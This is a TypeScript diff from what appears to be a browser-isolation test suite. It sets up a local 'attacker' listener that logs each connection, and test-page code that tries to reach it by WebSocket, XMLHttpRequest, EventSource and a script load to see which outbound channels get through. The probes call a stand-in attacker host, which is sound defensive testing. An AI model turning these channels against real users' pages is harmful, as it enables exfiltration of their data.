@@ -84,10 +84,11 @@ const imageOutcome = async (): Promise<string> =>
   });
 
 /**
- * Opens a socket to the attacker, starts a worker and loads a script of
- * the attacker's. A browser that refuses one may say so or say nothing,
- * so none is waited for: the attacker's server says what got out, and the
- * page what ran.
+ * Opens a socket, a request and an event stream to the attacker, and loads
+ * a script of the attacker's. A browser that refuses one may say so or say
+ * nothing, so none is waited for: the attacker's server says what got out,
+ * and the page what ran. (What a worker reaches: the workers page in
+ * attack-apps.ts.)
  */
 const startUnanswered = (): void => {
   try {
@@ -99,9 +100,19 @@ const startUnanswered = (): void => {
     // Refused outright.
   }
   try {
-    const worker = new Worker(\`data:text/javascript,fetch("\${attacker}/worker");postMessage(1)\`);
-    worker.addEventListener("message", () => {
-      document.body.dataset.worker = "ran";
+    const request = new XMLHttpRequest();
+    request.addEventListener("load", () => {
+      document.body.dataset.request = "ran";
+    });
+    request.open("GET", \`\${attacker}/request\`);
+    request.send();
+  } catch {
+    // Refused outright.
+  }
+  try {
+    const events = new EventSource(\`\${attacker}/events\`);
+    events.addEventListener("open", () => {
+      document.body.dataset.events = "ran";
     });
   } catch {
     // Refused outright.
@@ -241,15 +252,20 @@ export const serveAttacker = async (): Promise<{
   hits: string[];
   /** How many TCP connections reached it, asking anything or not. */
   connections: () => number;
+  /** Each TCP connection that reached it, in order, with what it asked. */
+  sockets: { asked: string[] }[];
   server: Server;
 }> => {
   const hits: string[] = [];
-  let connections = 0;
+  const sockets: { asked: string[] }[] = [];
+  const askedOn = new WeakMap<object, string[]>();
   const server = createServer((request, response) => {
     hits.push(request.url ?? "");
-    // A page, so a frame sent here loads it as any attacker's would.
+    askedOn.get(request.socket)?.push(request.url ?? "");
+    // A page, so a frame sent here loads it as any attacker's would, with
+    // an icon of its own, so no browser asks this listener for one.
     response.setHeader("content-type", "text/html");
-    response.end("stolen");
+    response.end('<!doctype html><link rel="icon" href="data:,">stolen');
   });
   // A WebSocket's opening request counts too, and gets no answer.
   server.on("upgrade", (request, socket) => {
@@ -257,8 +273,10 @@ export const serveAttacker = async (): Promise<{
     socket.destroy();
   });
   // A socket opened and never asked anything (a preconnect) counts here.
-  server.on("connection", () => {
-    connections += 1;
+  server.on("connection", (socket) => {
+    const asked: string[] = [];
+    askedOn.set(socket, asked);
+    sockets.push({ asked });
   });
   await once(server.listen(0, "127.0.0.1"), "listening");
   const address = server.address();
@@ -268,7 +286,8 @@ export const serveAttacker = async (): Promise<{
   return {
     url: `http://127.0.0.1:${address.port}`,
     hits,
-    connections: () => connections,
+    connections: () => sockets.length,
+    sockets,
     server,
   };
 };
